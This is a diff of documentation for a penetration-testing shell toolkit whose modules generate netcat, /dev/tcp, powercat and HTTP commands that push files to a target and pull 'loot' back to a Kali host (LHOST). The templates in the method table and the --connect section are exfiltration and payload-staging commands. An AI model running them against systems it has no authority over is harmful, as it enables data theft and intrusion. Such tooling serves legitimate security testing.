@@ -63,6 +63,15 @@ fzf over the results; the selection becomes the picked file. `locate` is a hard
 dependency for that path. Non-tty shells drive its prompts through the
 `II_PICK_PROMPTS` test hook (newline-separated answers).
 
+A second shared helper, `ii_pick_method <module> <keyword> <label<TAB>command ...>`
+in the same file, selects one of N labeled commands. With an empty keyword the
+candidates are all entries; with a keyword they are the entries whose label
+contains it (case-insensitive). One candidate is returned directly in `REPLY`
+(no TUI); several open an fzf picker over exactly those candidates; zero
+(keyword case) returns 2 with a stderr diagnostic. Cancel or missing fzf
+returns 1. The selected label is also set in `II_PICK_METHOD_LABEL`. Both
+bundled modules use it behind their `--pic` flag (see below).
+
 ## fast-http-cmdgen
 
 Fast HTTP file delivery in both directions. `upload` serves a Kali file and
@@ -70,8 +79,8 @@ prints the target-side download command; `download` runs `uploadserver` on Kali
 and prints the target-side upload command so the target pushes a file back.
 
 ```text
-ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]
-ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N]
+ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic [KEYWORD]]
+ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic [KEYWORD]]
 ```
 
 `--shell` selects the target shell and is required. It chooses the printed
@@ -127,6 +136,17 @@ On the Kali command line, quote Windows `rfile` values that contain backslashes
 (e.g. `--rfile '%TEMP%\x.exe'`) so the shell does not consume them; an unquoted
 backslash path can lose its separator and be misread as a bare filename.
 
+### --pic
+
+`--pic [KEYWORD]` selects one transfer method from the per-shell catalog above
+and copies just that target command to the clipboard (via `ii_zsh_clip_copy`)
+instead of printing the whole block; the local server still starts afterward.
+With no keyword and a single-method shell (e.g. download) it copies directly;
+with several methods it opens the fzf picker over them. A keyword narrows to the
+matching labels: one match copies directly, several open the picker over that
+subset, none errors with status 2. The copied text is only the target-side
+command — the thing to run on the target — never the Kali server line.
+
 Sources: [fast-http-cmdgen module](../src/module/fast-http-cmdgen.zsh),
 [contract](../test/contract/fast-http-cmdgen).
 
@@ -134,23 +154,29 @@ Sources: [fast-http-cmdgen module](../src/module/fast-http-cmdgen.zsh),
 
 Netcat file delivery in both directions, for targets where HTTP is filtered or
 noisy. `upload` runs a local `nc` listener that streams a Kali file to the
-target and prints the target-side receive command; `download` prints the
-target-side send command and receives into `$PWD/ii-loot`.
+target and prints the target-side receive commands; `download` prints the
+target-side send commands and receives into `$PWD/ii-loot`. Without `--pic` all
+of a shell's methods print; with `--pic` one is chosen and copied.
 
 ```text
-ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) --nc-path PATH [--lfile P] [--rdir D] [--lport N]
-ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) --nc-path PATH [--rfile P] [--ldir D] [--lport N]
+ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]
+ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]
 ```
 
 `--nc-path` is the nc location **on the target** (flag first, then the lowercase
-shell variable `nc_path`, then the live tmux `ii_` value) and is required; there
-is no picker for it. The Kali-side listener always uses `nc` from PATH.
+shell variable `nc_path`, then the live tmux `ii_` value). It is optional: when
+unset it defaults to `nc.exe` for `cmd`/`powershell` and `nc` for `bash`. Only
+the `nc` and `power` methods reference it; `powercat`, `devtcp`, and `busybox`
+use their own binary. The Kali-side backend always uses `nc` from PATH.
 
-| Shell | Target command (upload / download) | Notes |
+Each shell offers several transfer methods (the `--pic` catalog). In the default
+Kali-listens mode (`kl`) the target connects:
+
+| Shell | Methods (label) | Target command (upload / download) |
 | --- | --- | --- |
-| `cmd` | `<nc> LHOST PORT > rdir\file` / `<nc> -q 0 LHOST PORT < rfile` | backslash paths |
-| `powershell` | `cmd /c "<nc> LHOST PORT > ..."` / `cmd /c "<nc> -q 0 LHOST PORT < ..."` | wrapped in `cmd /c`: PS 5.1 `>` is UTF-16LE Out-File (corrupts binaries) and `<` input redirect is unsupported |
-| `bash` | `<nc> LHOST PORT > rdir/file` / `<nc> -q 0 LHOST PORT < rfile` | forward slashes |
+| `cmd` | `nc`, `power` | `<nc> LHOST PORT > rdir\file` / `<nc> -q 0 LHOST PORT < rfile`; `power` wraps the same in `powershell.exe -NoProfile -Command "..."` |
+| `powershell` | `nc`, `powercat` | `cmd /c "<nc> ..."` (PS 5.1 `>` is UTF-16LE and `<` unsupported) / `powercat.exe -c LHOST -p PORT -o\|-i rfile` |
+| `bash` | `nc`, `devtcp`, `busybox` | `<nc> ... > rdir/file`; `devtcp` = `cat > rfile < /dev/tcp/LHOST/PORT`; `busybox` = `busybox nc ...` |
 
 The download target command carries `-q 0` because traditional nc does not
 half-close on stdin EOF: without it the sender (and therefore the Kali
@@ -181,6 +207,30 @@ Download lands in `$PWD/ii-loot` (created if missing), overridable with
 `--ldir`. Unlike uploadserver, the nc listener writes one file per invocation,
 so the module applies the same `(N)` auto-rename scheme itself: an existing
 `report.exe` yields `report (1).exe`, then `report (2).exe`, and so on.
+
+### --pic
+
+Same selection model as fast-http-cmdgen: pick one method from the per-shell
+catalog above, copy just that target command to the clipboard, then start the
+Kali backend. One match copies directly; several open the fzf picker over the
+matched subset (or the full catalog with no keyword); none errors with status 2.
+
+### --connect (TLKC)
+
+By default (`kl`, Kali-listens-target-connects) Kali runs the `nc -l` listener
+and the target dials it, so `lhost` is required and the local port is probed.
+With `--connect` the direction flips to target-listens-kali-connects (`tl`):
+
+- The **target** command becomes a listen form — `<nc> -l -p PORT > rfile`
+  (upload) or `<nc> -l -p PORT < rfile` (download); only `nc` and `busybox` are
+  offered, since the connect-only methods cannot listen.
+- **Kali** dials the target instead of listening. It requires `rhost` (the
+  target IP) rather than `lhost`, and retries the connect in a loop until the
+  target listener accepts: a refused connect fails before any data flows, so the
+  wait is safe and there is no partial-transfer risk. The port is an explicit
+  `--lport` or `443` (no local bind test, since the listener is on the target).
+
+`--pic` and `--connect` combine: the catalog is built for the chosen mode first.
 
 Sources: [fast-nc-cmdgen module](../src/module/fast-nc-cmdgen.zsh),
 [contract](../test/contract/fast-nc-cmdgen).
